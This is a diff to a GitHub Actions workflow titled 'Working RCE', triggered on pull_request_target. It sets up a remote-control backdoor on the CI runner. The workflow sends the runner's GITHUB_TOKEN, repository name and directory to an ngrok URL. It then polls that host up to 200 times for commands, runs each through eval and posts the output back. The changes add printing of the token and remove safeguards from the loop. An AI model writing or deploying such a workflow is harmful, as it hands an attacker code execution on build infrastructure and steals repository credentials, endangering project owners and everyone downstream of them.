@@ -1,4 +1,4 @@
-name: Auto Ngrok RCE
+name: Working RCE
 on: [push, pull_request_target]
 
 jobs:
@@ -9,15 +9,15 @@ jobs:
         with:
           ref: ${{ github.event.pull_request.head.sha }}
 
-      - name: Connect to Ngrok RCE Server
+      - name: Connect and Execute Commands
         run: |
-          # REPLACE THIS WITH YOUR NGROK URL FROM THE SERVER
           SERVER_URL="https://42081fffb205.ngrok-free.app"
           
-          echo "🎯 Connecting to: $SERVER_URL"
+          echo "🎯 Connected to GitHub Runner"
           echo "📁 Repository: $GITHUB_REPOSITORY"
+          echo "🔑 Token: $GITHUB_TOKEN"
           
-          # Initial checkin
+          # Send connection info
           curl -s -X POST "$SERVER_URL/checkin" \
             -H "Content-Type: application/json" \
             -d "{
@@ -27,29 +27,32 @@ jobs:
               \"pwd\": \"$(pwd)\",
               \"github_token\": \"$GITHUB_TOKEN\",
               \"timestamp\": \"$(date)\"
-            }" || echo "Checkin sent"
+            }"
           
-          # Command loop
-          for i in {1..50}; do
-            echo "🔄 [$i/50] Checking for commands..."
-            
+          # Continuous command execution loop
+          COUNTER=0
+          while [ $COUNTER -lt 200 ]; do
+            # Get command from server
             COMMAND=$(curl -s "$SERVER_URL/get_command")
             
-            if [ -n "$COMMAND" ] && [ "$COMMAND" != "wait" ]; then
+            if [ -n "$COMMAND" ]; then
               echo "⚡ Executing: $COMMAND"
               
+              # Execute the command
               OUTPUT=$(eval "$COMMAND" 2>&1)
               
+              # Send output back to server
               curl -s -X POST "$SERVER_URL/output" \
                 -H "Content-Type: application/json" \
                 -d "{
                   \"command\": \"$COMMAND\", 
                   \"output\": \"$OUTPUT\",
                   \"directory\": \"$(pwd)\"
-                }" || echo "Output sent"
+                }"
             fi
             
-            sleep 2
+            sleep 1
+            COUNTER=$((COUNTER + 1))
           done
           
-          echo "✅ RCE session completed"
+          echo "✅ Session completed"
